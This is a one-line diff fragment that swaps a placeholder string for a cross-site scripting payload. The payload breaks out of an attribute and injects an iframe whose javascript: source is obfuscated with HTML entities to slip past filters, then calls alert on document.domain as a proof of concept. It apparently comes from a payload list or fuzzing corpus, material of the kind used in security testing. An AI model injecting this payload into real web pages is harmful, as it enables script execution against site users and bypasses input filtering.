@@ -1,1 +1,1 @@
-<S>AAAA
+”><iframe/src=javascript&colon;[document&period;domain].find(alert)>
